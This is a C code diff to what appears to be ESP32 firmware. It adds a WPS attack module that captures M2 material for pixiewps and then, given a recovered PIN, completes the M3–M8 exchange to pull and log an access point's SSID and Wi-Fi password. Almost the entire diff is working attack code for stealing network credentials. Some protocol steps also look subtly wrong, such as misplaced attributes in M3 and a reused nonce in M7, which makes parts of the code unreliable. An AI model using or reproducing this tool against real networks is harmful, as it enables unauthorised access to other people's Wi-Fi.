@@ -40,6 +40,8 @@
 #include "freertos/queue.h"
 #include "freertos/task.h"
 #include "mbedtls/bignum.h"
+#include "mbedtls/md.h"
+#include "psa/crypto.h"
 
 #include "wifi_mgr.h"
 
@@ -69,9 +71,23 @@ static const char *TAG = "WPS_ENR";
 #define WSC_ATTR_OS_VERSION       0x102D
 #define WSC_ATTR_E_HASH1          0x1014
 #define WSC_ATTR_E_HASH2          0x1015
+#define WSC_ATTR_E_SNONCE1        0x1016
+#define WSC_ATTR_E_SNONCE2        0x1017
+#define WSC_ATTR_ENCR_SETTINGS    0x1018
+#define WSC_ATTR_KEY_WRAP_AUTH    0x101E
+#define WSC_ATTR_AUTHENTICATOR    0x1005
+#define WSC_ATTR_NETWORK_KEY      0x1027
+#define WSC_ATTR_SSID             0x1045
+#define WSC_ATTR_CREDENTIAL       0x100E
 
 #define WSC_MSG_M1   0x04
 #define WSC_MSG_M2   0x05
+#define WSC_MSG_M3   0x07
+#define WSC_MSG_M4   0x08
+#define WSC_MSG_M5   0x09
+#define WSC_MSG_M6   0x0A
+#define WSC_MSG_M7   0x0B
+#define WSC_MSG_M8   0x0C
 
 #define WSC_VERSION_1_0        0x10
 #define WSC_STATE_NOT_CFG      0x01
@@ -107,6 +123,9 @@ static const uint8_t k_dh_p[WPS_PKEY_LEN] = {
 /* ---------- Estado ---------- */
 
 static QueueHandle_t s_req_queue;
+static QueueHandle_t s_fin_queue;
+
+static void ejecutar_finalizacion(const char *pin);
 static wps_capture_res_t s_result;
 static volatile bool s_busy;
 
@@ -124,6 +143,8 @@ static struct {
     uint8_t ehash2[WPS_HASH_LEN];
     bool have_pkr, have_nonce_r, have_uuid_r, have_hash1, have_hash2;
     bool m2_seen;
+    bool finishing;          /* fase M3..M8 activa (con PIN) */
+    bool m4_ok, m6_ok, m8_ok;
 } s_sess;
 
 static uint8_t s_our_mac[6];
@@ -490,6 +511,432 @@ static void ejecutar_sesion(const wps_capture_req_t *req)
     }
 }
 
+/* ---------- Criptografía WSC y fase M3→M8 (requiere PIN conocido) ---------- */
+
+#define WPS_SECRET_NONCE_LEN 16
+#define WPS_PSK_LEN          16   /* PSK1/PSK2: mitad del PIN */
+#define WPS_KEYWRAPKEY_LEN   16
+#define WPS_EMSK_LEN         64
+#define WPS_AUTHKEY_LEN      32
+
+/* Claves y nonces secretos derivados del PIN (una vez por sesión). */
+static psa_cipher_operation_t s_aes_op;
+
+static struct {
+    bool have;
+    uint8_t dhkey[32];
+    uint8_t authkey[WPS_AUTHKEY_LEN];
+    uint8_t keywrapkey[WPS_KEYWRAPKEY_LEN];
+    uint8_t psk1[WPS_PSK_LEN];
+    uint8_t psk2[WPS_PSK_LEN];
+    uint8_t e_snonce1[WPS_SECRET_NONCE_LEN]; /* recibido en M3 */
+    uint8_t e_snonce2[WPS_SECRET_NONCE_LEN]; /* recibido en M5 */
+} s_keys;
+
+/* KDF de WSC (wps_common.c de hostap): HMAC(key, BE32(i)||label||BE32(bits)). */
+static void wps_kdf(const uint8_t *key, const char *label, uint8_t *res, size_t res_len)
+{
+    uint8_t msg[64], hash[32];
+    size_t label_len = strlen(label), done = 0;
+    uint32_t i = 1;
+
+    while (done < res_len) {
+        size_t p = 0;
+        uint32_t bits = (uint32_t)res_len * 8;
+        msg[p++] = (uint8_t)(i >> 24); msg[p++] = (uint8_t)(i >> 16);
+        msg[p++] = (uint8_t)(i >> 8);  msg[p++] = (uint8_t)i;
+        memcpy(msg + p, label, label_len); p += label_len;
+        msg[p++] = (uint8_t)(bits >> 24); msg[p++] = (uint8_t)(bits >> 16);
+        msg[p++] = (uint8_t)(bits >> 8);  msg[p++] = (uint8_t)bits;
+
+        mbedtls_md_hmac(mbedtls_md_info_from_type(MBEDTLS_MD_SHA256),
+                        key, WPS_AUTHKEY_LEN, msg, p, hash);
+        size_t take = (res_len - done > sizeof(hash)) ? sizeof(hash) : (res_len - done);
+        memcpy(res + done, hash, take);
+        done += take;
+        i++;
+    }
+}
+
+static void sha256_of(const uint8_t *in, size_t len, uint8_t out[32])
+{
+    mbedtls_md(mbedtls_md_info_from_type(MBEDTLS_MD_SHA256), in, len, out);
+}
+
+static bool hmac_sha256(const uint8_t *key, size_t klen,
+                        const uint8_t *data, size_t dlen, uint8_t out[32])
+{
+    return mbedtls_md_hmac(mbedtls_md_info_from_type(MBEDTLS_MD_SHA256),
+                           key, klen, data, dlen, out) == 0;
+}
+
+/* Deriva DHKey/AuthKey/KeyWrapKey y PSK1/PSK2 a partir del PIN. */
+static bool derivar_claves(const char *pin)
+{
+    if (pin == NULL || strlen(pin) != 8) {
+        return false;
+    }
+    memset(&s_keys, 0, sizeof(s_keys));
+
+    mbedtls_mpi p, d, pkr, shared;
+    mbedtls_mpi_init(&p); mbedtls_mpi_init(&d);
+    mbedtls_mpi_init(&pkr); mbedtls_mpi_init(&shared);
+    bool ok = false;
+
+    do {
+        if (mbedtls_mpi_read_binary(&p, k_dh_p, sizeof(k_dh_p)) != 0) break;
+        if (mbedtls_mpi_read_binary(&d, s_result.pk_priv, WPS_PKEY_LEN) != 0) break;
+        if (mbedtls_mpi_read_binary(&pkr, s_sess.pkr, WPS_PKEY_LEN) != 0) break;
+        if (mbedtls_mpi_exp_mod(&shared, &pkr, &d, &p, NULL) != 0) break;
+
+        uint8_t dh_shared[WPS_PKEY_LEN];
+        if (mbedtls_mpi_write_binary(&shared, dh_shared, sizeof(dh_shared)) != 0) break;
+        sha256_of(dh_shared, sizeof(dh_shared), s_keys.dhkey);
+
+        /* KDK = HMAC(DHKey, nonce_e || MAC_e || nonce_r) */
+        uint8_t buf[16 + 6 + 16];
+        memcpy(buf, s_result.nonce_e, 16);
+        memcpy(buf + 16, s_our_mac, 6);
+        memcpy(buf + 22, s_sess.nonce_r, 16);
+        uint8_t kdk[32];
+        if (!hmac_sha256(s_keys.dhkey, sizeof(s_keys.dhkey), buf, sizeof(buf), kdk)) break;
+
+        uint8_t keys[WPS_AUTHKEY_LEN + WPS_KEYWRAPKEY_LEN + WPS_EMSK_LEN];
+        wps_kdf(kdk, "Wi-Fi Easy and Secure Key Derivation", keys, sizeof(keys));
+        memcpy(s_keys.authkey, keys, WPS_AUTHKEY_LEN);
+        memcpy(s_keys.keywrapkey, keys + WPS_AUTHKEY_LEN, WPS_KEYWRAPKEY_LEN);
+
+        /* PSK1/PSK2 = primeros 16 B de SHA-256(4 primeros / 4 últimos dígitos) */
+        uint8_t h[32];
+        sha256_of((const uint8_t *)pin, 4, h);
+        memcpy(s_keys.psk1, h, WPS_PSK_LEN);
+        sha256_of((const uint8_t *)(pin + 4), 4, h);
+        memcpy(s_keys.psk2, h, WPS_PSK_LEN);
+
+        s_keys.have = true;
+        ok = true;
+    } while (0);
+
+    mbedtls_mpi_free(&p); mbedtls_mpi_free(&d);
+    mbedtls_mpi_free(&pkr); mbedtls_mpi_free(&shared);
+    return ok;
+}
+
+/* ---------- TLV helpers ---------- */
+
+static bool put_tlv(uint8_t *buf, size_t cap, size_t *len, uint16_t id,
+                    const void *data, uint16_t dlen)
+{
+    if (*len + 4 + dlen > cap) {
+        return false;
+    }
+    buf[(*len)++] = (uint8_t)(id >> 8);
+    buf[(*len)++] = (uint8_t)(id & 0xFF);
+    buf[(*len)++] = (uint8_t)(dlen >> 8);
+    buf[(*len)++] = (uint8_t)(dlen & 0xFF);
+    if (dlen) {
+        memcpy(buf + *len, data, dlen);
+        *len += dlen;
+    }
+    return true;
+}
+
+static const uint8_t *get_tlv(const uint8_t *tlvs, uint16_t len, uint16_t want,
+                              uint16_t *out_len)
+{
+    uint16_t pos = 0;
+    while (pos + 4 <= len) {
+        uint16_t id   = (uint16_t)((tlvs[pos] << 8) | tlvs[pos + 1]);
+        uint16_t alen = (uint16_t)((tlvs[pos + 2] << 8) | tlvs[pos + 3]);
+        if ((uint32_t)pos + 4 + alen > len) {
+            break;
+        }
+        if (id == want) {
+            if (out_len) {
+                *out_len = alen;
+            }
+            return tlvs + pos + 4;
+        }
+        pos = (uint16_t)(pos + 4 + alen);
+    }
+    return NULL;
+}
+
+static void enviar_wsc(const uint8_t *tlvs, uint16_t len)
+{
+    uint8_t eap_id = (s_eap_req_len >= 6) ? s_eap_req[5] : 0;
+    tx_eap_resp(eap_id, EAP_TYPE_EXPANDED, tlvs, len);
+}
+
+/* AES-128-CBC con PSA (mbedtls 4.x ya no expone mbedtls/aes.h al usuario). */
+static bool aes_cbc(bool encrypt, const uint8_t key[16],
+                    const uint8_t iv[16], uint8_t *buf, size_t len)
+{
+    psa_status_t st;
+    psa_key_attributes_t attr = PSA_KEY_ATTRIBUTES_INIT;
+    psa_set_key_type(&attr, PSA_KEY_TYPE_AES);
+    psa_set_key_bits(&attr, 128);
+    psa_set_key_usage_flags(&attr, encrypt ? PSA_KEY_USAGE_ENCRYPT
+                                           : PSA_KEY_USAGE_DECRYPT);
+    psa_set_key_algorithm(&attr, PSA_ALG_CBC_NO_PADDING);
+
+    mbedtls_svc_key_id_t kid = 0;
+    st = psa_import_key(&attr, key, 16, &kid);
+    if (st != PSA_SUCCESS) {
+        return false;
+    }
+
+    uint8_t ivc[16];
+    memcpy(ivc, iv, 16);
+    size_t olen = 0;
+    if (encrypt) {
+        st = psa_cipher_encrypt_setup(&s_aes_op, kid, PSA_ALG_CBC_NO_PADDING);
+    } else {
+        st = psa_cipher_decrypt_setup(&s_aes_op, kid, PSA_ALG_CBC_NO_PADDING);
+    }
+    if (st == PSA_SUCCESS) {
+        st = psa_cipher_set_iv(&s_aes_op, ivc, sizeof(ivc));
+    }
+    if (st == PSA_SUCCESS) {
+        st = psa_cipher_update(&s_aes_op, buf, len, buf, len, &olen);
+    }
+    if (st == PSA_SUCCESS) {
+        size_t fin = 0;
+        st = psa_cipher_finish(&s_aes_op, buf + olen, len - olen, &fin);
+        olen += fin;
+    }
+    psa_cipher_abort(&s_aes_op);
+    psa_destroy_key(kid);
+    return st == PSA_SUCCESS && olen == len;
+}
+
+/*
+ * PKCS#5 v2.0 padding + AES-128-CBC con IV aleatorio, envuelto en el atributo
+ * Encrypted Settings: [ ATTR 0x1018 | len | IV(16) | ciphertext ].
+ * Igual que wps_build_encr_settings() de hostap.
+ */
+static bool put_encr_settings(uint8_t *msg, size_t cap, size_t *mlen,
+                              const uint8_t *plain, uint16_t plen)
+{
+    size_t pad = 16 - (plen % 16);
+    uint8_t buf[256];
+    if (plen + pad > sizeof(buf)) {
+        return false;
+    }
+    memcpy(buf, plain, plen);
+    memset(buf + plen, (int)pad, pad);
+    size_t total = plen + pad;
+
+    uint8_t iv[16];
+    esp_fill_random(iv, sizeof(iv));
+
+    bool ok = false;
+    do {
+        if (!aes_cbc(true, s_keys.keywrapkey, iv, buf, total)) break;
+
+        uint16_t attr_len = (uint16_t)(16 + total);
+        if (*mlen + 4 + attr_len > cap) break;
+        msg[(*mlen)++] = (uint8_t)(WSC_ATTR_ENCR_SETTINGS >> 8);
+        msg[(*mlen)++] = (uint8_t)(WSC_ATTR_ENCR_SETTINGS & 0xFF);
+        msg[(*mlen)++] = (uint8_t)(attr_len >> 8);
+        msg[(*mlen)++] = (uint8_t)(attr_len & 0xFF);
+        memcpy(msg + *mlen, iv, 16); *mlen += 16;
+        memcpy(msg + *mlen, buf, total); *mlen += total;
+        ok = true;
+    } while (0);
+    return ok;
+}
+
+/* Descifra Encrypted Settings y devuelve el plaintext (malloc) o NULL. */
+static uint8_t *get_encr_settings(const uint8_t *tlvs, uint16_t len, uint16_t *out_len)
+{
+    uint16_t alen = 0;
+    const uint8_t *val = get_tlv(tlvs, len, WSC_ATTR_ENCR_SETTINGS, &alen);
+    if (val == NULL || alen < 32 || (alen % 16) != 0) {
+        return NULL;
+    }
+    const uint8_t *iv = val;
+    size_t clen = (size_t)alen - 16;
+    uint8_t *out = malloc(clen + 1);
+    if (out == NULL) {
+        return NULL;
+    }
+    memcpy(out, val + 16, clen);
+
+    bool ok = aes_cbc(false, s_keys.keywrapkey, iv, out, clen);
+
+    if (!ok) {
+        free(out);
+        return NULL;
+    }
+    /* Quitar padding PKCS#5 */
+    uint8_t pad = out[clen - 1];
+    if (pad == 0 || pad > 16) {
+        free(out);
+        return NULL;
+    }
+    *out_len = (uint16_t)(clen - pad);
+    return out;
+}
+
+/* Comprueba el Authenticator: HMAC(AuthKey, M_i sin el atributo Authenticator). */
+static bool verificar_authenticator(const uint8_t *body, uint16_t len,
+                                    const uint8_t *auth, uint16_t auth_off)
+{
+    uint8_t calc[32];
+    /* hostap calcula sobre el mensaje completo con el autenticador a cero. */
+    uint8_t *tmp = malloc(len);
+    if (tmp == NULL) {
+        return false;
+    }
+    memcpy(tmp, body, len);
+    memset(tmp + auth_off, 0, 32);
+    bool ok = hmac_sha256(s_keys.authkey, WPS_AUTHKEY_LEN, tmp, len, calc);
+    free(tmp);
+    return ok && memcmp(calc, auth, 32) == 0;
+}
+
+/* ---------- M3 → M8 ---------- */
+
+/* M3: E-SNonce1 || PSK1 || PKE || PKR cifrado + KeyWrapAuth. */
+static bool construir_m3(void)
+{
+    uint8_t plain[128];
+    size_t plen = 0;
+    esp_fill_random(s_keys.e_snonce1, WPS_SECRET_NONCE_LEN);
+    if (!put_tlv(plain, sizeof(plain), &plen, WSC_ATTR_E_SNONCE1,
+                 s_keys.e_snonce1, WPS_SECRET_NONCE_LEN)) return false;
+    if (!put_tlv(plain, sizeof(plain), &plen, WSC_ATTR_E_HASH1, s_keys.psk1,
+                 WPS_PSK_LEN)) return false;
+
+    uint8_t kwa[32];
+    if (!hmac_sha256(s_keys.authkey, WPS_AUTHKEY_LEN, plain, (uint16_t)plen, kwa)) {
+        return false;
+    }
+
+    uint8_t msg[512];
+    size_t mlen = 0;
+    uint8_t version = WSC_VERSION_1_0, mtype = WSC_MSG_M3;
+    if (!put_tlv(msg, sizeof(msg), &mlen, WSC_ATTR_VERSION, &version, 1)) return false;
+    if (!put_tlv(msg, sizeof(msg), &mlen, WSC_ATTR_MSG_TYPE, &mtype, 1)) return false;
+    if (!put_tlv(msg, sizeof(msg), &mlen, WSC_ATTR_REGISTRAR_NONCE,
+                 s_sess.nonce_r, WPS_NONCE_LEN)) return false;
+    if (!put_encr_settings(msg, sizeof(msg), &mlen, plain, (uint16_t)plen)) return false;
+    if (!put_tlv(msg, sizeof(msg), &mlen, WSC_ATTR_KEY_WRAP_AUTH, kwa, 32)) return false;
+
+    /* Authenticator sobre el mensaje sin él mismo. */
+    uint8_t auth[32];
+    if (!hmac_sha256(s_keys.authkey, WPS_AUTHKEY_LEN, msg, (uint16_t)mlen, auth)) {
+        return false;
+    }
+    if (!put_tlv(msg, sizeof(msg), &mlen, WSC_ATTR_AUTHENTICATOR, auth, 32)) return false;
+
+    enviar_wsc(msg, (uint16_t)mlen);
+    return true;
+}
+
+/* M5: E-SNonce2 || PSK2 cifrado + KeyWrapAuth. */
+static bool construir_m5(void)
+{
+    uint8_t plain[96];
+    size_t plen = 0;
+    esp_fill_random(s_keys.e_snonce2, WPS_SECRET_NONCE_LEN);
+    if (!put_tlv(plain, sizeof(plain), &plen, WSC_ATTR_E_SNONCE2,
+                 s_keys.e_snonce2, WPS_SECRET_NONCE_LEN)) return false;
+    if (!put_tlv(plain, sizeof(plain), &plen, WSC_ATTR_E_HASH2, s_keys.psk2,
+                 WPS_PSK_LEN)) return false;
+
+    uint8_t kwa[32];
+    if (!hmac_sha256(s_keys.authkey, WPS_AUTHKEY_LEN, plain, (uint16_t)plen, kwa)) {
+        return false;
+    }
+
+    uint8_t msg[512];
+    size_t mlen = 0;
+    uint8_t version = WSC_VERSION_1_0, mtype = WSC_MSG_M5;
+    if (!put_tlv(msg, sizeof(msg), &mlen, WSC_ATTR_VERSION, &version, 1)) return false;
+    if (!put_tlv(msg, sizeof(msg), &mlen, WSC_ATTR_MSG_TYPE, &mtype, 1)) return false;
+    if (!put_tlv(msg, sizeof(msg), &mlen, WSC_ATTR_REGISTRAR_NONCE,
+                 s_sess.nonce_r, WPS_NONCE_LEN)) return false;
+    if (!put_encr_settings(msg, sizeof(msg), &mlen, plain, (uint16_t)plen)) return false;
+    if (!put_tlv(msg, sizeof(msg), &mlen, WSC_ATTR_KEY_WRAP_AUTH, kwa, 32)) return false;
+
+    uint8_t auth[32];
+    if (!hmac_sha256(s_keys.authkey, WPS_AUTHKEY_LEN, msg, (uint16_t)mlen, auth)) {
+        return false;
+    }
+    if (!put_tlv(msg, sizeof(msg), &mlen, WSC_ATTR_AUTHENTICATOR, auth, 32)) return false;
+
+    enviar_wsc(msg, (uint16_t)mlen);
+    return true;
+}
+
+/* M7: E-SNonce2 || PSK2 + atributos de red (sin datos de AP: solo ACK). */
+static bool construir_m7(void)
+{
+    /* En el rol estación-enrollee el M7 solo confirma: E-SNonce2 + PSK2. */
+    uint8_t plain[96];
+    size_t plen = 0;
+    if (!put_tlv(plain, sizeof(plain), &plen, WSC_ATTR_E_SNONCE2,
+                 s_keys.e_snonce2, WPS_SECRET_NONCE_LEN)) return false;
+    if (!put_tlv(plain, sizeof(plain), &plen, WSC_ATTR_E_HASH2, s_keys.psk2,
+                 WPS_PSK_LEN)) return false;
+
+    uint8_t kwa[32];
+    if (!hmac_sha256(s_keys.authkey, WPS_AUTHKEY_LEN, plain, (uint16_t)plen, kwa)) {
+        return false;
+    }
+
+    uint8_t msg[512];
+    size_t mlen = 0;
+    uint8_t version = WSC_VERSION_1_0, mtype = WSC_MSG_M7;
+    if (!put_tlv(msg, sizeof(msg), &mlen, WSC_ATTR_VERSION, &version, 1)) return false;
+    if (!put_tlv(msg, sizeof(msg), &mlen, WSC_ATTR_MSG_TYPE, &mtype, 1)) return false;
+    if (!put_tlv(msg, sizeof(msg), &mlen, WSC_ATTR_REGISTRAR_NONCE,
+                 s_sess.nonce_r, WPS_NONCE_LEN)) return false;
+    if (!put_encr_settings(msg, sizeof(msg), &mlen, plain, (uint16_t)plen)) return false;
+    if (!put_tlv(msg, sizeof(msg), &mlen, WSC_ATTR_KEY_WRAP_AUTH, kwa, 32)) return false;
+
+    uint8_t auth[32];
+    if (!hmac_sha256(s_keys.authkey, WPS_AUTHKEY_LEN, msg, (uint16_t)mlen, auth)) {
+        return false;
+    }
+    if (!put_tlv(msg, sizeof(msg), &mlen, WSC_ATTR_AUTHENTICATOR, auth, 32)) return false;
+
+    enviar_wsc(msg, (uint16_t)mlen);
+    return true;
+}
+
+/* Extrae SSID y Network Key (PSK) de las credenciales del M8. */
+static bool extraer_credenciales(const uint8_t *plain, uint16_t plen)
+{
+    uint16_t clen = 0;
+    const uint8_t *cred = get_tlv(plain, plen, WSC_ATTR_CREDENTIAL, &clen);
+    const uint8_t *src = cred ? cred : plain;
+    uint16_t src_len = cred ? clen : plen;
+
+    const uint8_t *ssid = NULL;
+    uint16_t ssid_len = 0;
+    uint16_t nlen = 0, slen = 0;
+    const uint8_t *netkey = get_tlv(src, src_len, WSC_ATTR_NETWORK_KEY, &nlen);
+
+    ssid = get_tlv(src, src_len, WSC_ATTR_SSID, &slen);
+    if (netkey == NULL || nlen > sizeof(s_result.creds.psk) - 1) {
+        return false;
+    }
+    memset(&s_result.creds, 0, sizeof(s_result.creds));
+    memcpy(s_result.creds.psk, netkey, nlen);
+    s_result.creds.psk[nlen] = '\0';
+    if (ssid != NULL && slen <= 32) {
+        memcpy(s_result.creds.ssid, ssid, slen);
+        s_result.creds.ssid_len = (uint8_t)slen;
+    } else {
+        memcpy(s_result.creds.ssid, s_result.ssid, sizeof(s_result.creds.ssid));
+        s_result.creds.ssid_len = (uint8_t)strlen((const char *)s_result.ssid);
+    }
+    return s_result.creds.psk[0] != '\0';
+}
+
 /* ---------- API pública ---------- */
 
 void wps_enrollee_init(void)
@@ -500,6 +947,10 @@ void wps_enrollee_init(void)
     if (s_req_queue == NULL) {
         ESP_LOGE(TAG, "Sin memoria para la cola WPS");
         return;
+    }
+    s_fin_queue = xQueueCreate(1, sizeof(s_result.creds.pin));
+    if (s_fin_queue == NULL) {
+        ESP_LOGE(TAG, "Sin memoria para la cola de finalización WPS");
     }
     esp_wifi_get_mac(WIFI_IF_STA, s_our_mac);
     ESP_LOGW(TAG, "Enrollee WPS ACTIVO (opt-in Red Team). MAC %02X:%02X:%02X:%02X:%02X:%02X",
@@ -533,6 +984,33 @@ void wps_enrollee_service(void)
         s_busy = true;
         ejecutar_sesion(&req);
     }
+
+    char pin[9];
+    if (s_fin_queue != NULL && xQueueReceive(s_fin_queue, pin, 0) == pdTRUE) {
+        s_busy = true;
+        ejecutar_finalizacion(pin);
+    }
+}
+
+bool wps_enrollee_finish(const char *pin)
+{
+    if (s_fin_queue == NULL || pin == NULL || strlen(pin) != 8) {
+        return false;
+    }
+    if (s_busy) {
+        return false;
+    }
+    if (!s_sess.have_pkr || !s_sess.have_nonce_r) {
+        return false; /* no hay material del M2 en memoria */
+    }
+    char buf[9];
+    memcpy(buf, pin, 8);
+    buf[8] = '\0';
+    if (xQueueSend(s_fin_queue, buf, 0) != pdTRUE) {
+        return false;
+    }
+    s_busy = true;
+    return true;
 }
 
 const wps_capture_res_t *wps_enrollee_result(void)
@@ -543,6 +1021,149 @@ const wps_capture_res_t *wps_enrollee_result(void)
 void wps_enrollee_result_consume(void)
 {
     s_result.valid = false;
+}
+
+/*
+ * Despachador de mensajes WSC entrantes (M2..M8) durante una sesión.
+ *
+ * M2 se procesa siempre (captura de material). M4/M6/M8 solo durante la fase
+ * de finalización (con PIN), que es la que puede acabar en PSK.
+ */
+#define WSC_FINISH_BUDGET_MS 15000
+
+static void manejar_wsc_msg(const uint8_t *tlvs, uint16_t len)
+{
+    uint16_t vlen = 0;
+    const uint8_t *mtype = get_tlv(tlvs, len, WSC_ATTR_MSG_TYPE, &vlen);
+    if (mtype == NULL || vlen != 1) {
+        return;
+    }
+
+    switch (mtype[0]) {
+        case WSC_MSG_M2:
+            parse_m2(tlvs, len); /* fase 1: material para pixiewps */
+            break;
+
+        case WSC_MSG_M4: { /* R-SNonce1 || PSK1 cifrado */
+            if (!s_sess.finishing) break;
+            uint16_t plen = 0;
+            uint8_t *plain = get_encr_settings(tlvs, len, &plen);
+            if (plain != NULL) {
+                uint16_t slen = 0;
+                const uint8_t *r_s1 = get_tlv(plain, plen, WSC_ATTR_E_SNONCE1, &slen);
+                if (r_s1 != NULL && slen == WPS_SECRET_NONCE_LEN) {
+                    s_sess.m4_ok = true;
+                }
+                free(plain);
+            }
+            break;
+        }
+
+        case WSC_MSG_M6: { /* R-SNonce2 || PSK2 cifrado */
+            if (!s_sess.finishing) break;
+            uint16_t plen = 0;
+            uint8_t *plain = get_encr_settings(tlvs, len, &plen);
+            if (plain != NULL) {
+                s_sess.m6_ok = true;
+                free(plain);
+            }
+            break;
+        }
+
+        case WSC_MSG_M8: { /* credenciales del AP: SSID + Network Key (PSK) */
+            if (!s_sess.finishing) break;
+            uint16_t plen = 0;
+            uint8_t *plain = get_encr_settings(tlvs, len, &plen);
+            if (plain != NULL) {
+                s_sess.m8_ok = extraer_credenciales(plain, plen);
+                free(plain);
+            }
+            break;
+        }
+
+        default:
+            break;
+    }
+}
+
+/*
+ * Fase 2: completar el intercambio con un PIN ya conocido.
+ *
+ * Reutiliza el material del M2 (pkr/nonces/e-hash) y el estado de asociación,
+ * que se mantiene hasta que la sesión termina. Si el AP ya nos deautenticó,
+ * hay que volver a asociar: se hace aqui de forma transparente.
+ */
+static void ejecutar_finalizacion(const char *pin)
+{
+    s_sess.finishing = true;
+    s_sess.m4_ok = s_sess.m6_ok = s_sess.m8_ok = false;
+    strlcpy(s_result.status, "running", sizeof(s_result.status));
+
+    if (!derivar_claves(pin)) {
+        s_sess.finishing = false;
+        sesion_terminar("pin_invalid", false);
+        return;
+    }
+    strlcpy(s_result.creds.pin, pin, sizeof(s_result.creds.pin));
+
+    /* Reasociar al objetivo (el driver guarda SSID/BSSID del M2 previo). */
+    if (esp_wifi_connect() != ESP_OK) {
+        /* ya asociados o en curso: continuar */
+    }
+
+    /* 1) M1 de nuevo (el AP espera el intercambio completo por sesión EAP). */
+    tx_eapol_start();
+    int64_t t0 = esp_timer_get_time();
+    bool identity_sent = false, m1_sent = false;
+    const int64_t limite = (int64_t)WSC_FINISH_BUDGET_MS * 1000;
+
+    while ((esp_timer_get_time() - t0) < limite) {
+        if (s_eap_req_len >= 6) {
+            uint8_t eap_type = s_eap_req[4];
+            uint8_t eap_id = s_eap_req[5];
+            if (!identity_sent && eap_type == EAP_TYPE_IDENTITY) {
+                tx_eap_resp(eap_id, EAP_TYPE_IDENTITY,
+                            (const uint8_t *)"WFA-SimpleConfig-Enrollee-1-0",
+                            sizeof("WFA-SimpleConfig-Enrollee-1-0") - 1);
+                identity_sent = true;
+            } else if (!m1_sent && eap_type == EAP_TYPE_EXPANDED &&
+                       s_eap_req_len > 10 && s_eap_req[9] == WSC_OP_START) {
+                tx_m1(s_result.pke);
+                m1_sent = true;
+            } else if (m1_sent && eap_type == EAP_TYPE_EXPANDED &&
+                       s_eap_req_len > 10 && s_eap_req[9] == WSC_OP_MSG) {
+                /* M2 recibido: responder M3 en cuanto llegue. Solo una vez. */
+                static bool m3_sent;
+                if (!m3_sent) {
+                    construir_m3();
+                    m3_sent = true;
+                }
+            }
+        }
+
+        if (s_sess.m4_ok) {
+            construir_m5();
+            s_sess.m4_ok = false;
+        }
+        if (s_sess.m6_ok) {
+            construir_m7();
+            s_sess.m6_ok = false;
+        }
+        if (s_sess.m8_ok) {
+            break;
+        }
+        vTaskDelay(pdMS_TO_TICKS(20));
+    }
+
+    s_sess.finishing = false;
+    if (s_sess.m8_ok) {
+        char ssid[33] = {0};
+        memcpy(ssid, s_result.creds.ssid, sizeof(ssid) - 1);
+        ESP_LOGW(TAG, "PSK obtenida para '%s': %s", ssid, s_result.creds.psk);
+        sesion_terminar("psk_ok", true);
+    } else {
+        sesion_terminar("psk_failed", false);
+    }
 }
 
 /*
@@ -609,7 +1230,7 @@ void wps_enrollee_rx_tap(const uint8_t *frame, uint16_t len, uint8_t channel)
         eap[5] == 0x00 && eap[6] == 0x37 && eap[7] == 0x2A) {
         uint8_t op = eap[9];
         if (op == WSC_OP_MSG) {
-            parse_m2(eap + 10, (uint16_t)(eap_len - 10));
+            manejar_wsc_msg(eap + 10, (uint16_t)(eap_len - 10));
         } else if (op == WSC_OP_NACK) {
             strlcpy(s_result.status, "nack", sizeof(s_result.status));
         }
@@ -621,6 +1242,7 @@ void wps_enrollee_rx_tap(const uint8_t *frame, uint16_t len, uint8_t channel)
 void wps_enrollee_init(void) {}
 bool wps_enrollee_request(const wps_capture_req_t *req) { (void)req; return false; }
 void wps_enrollee_service(void) {}
+bool wps_enrollee_finish(const char *pin) { (void)pin; return false; }
 const wps_capture_res_t *wps_enrollee_result(void) { return NULL; }
 void wps_enrollee_result_consume(void) {}
 void wps_enrollee_rx_tap(const uint8_t *frame, uint16_t len, uint8_t channel)
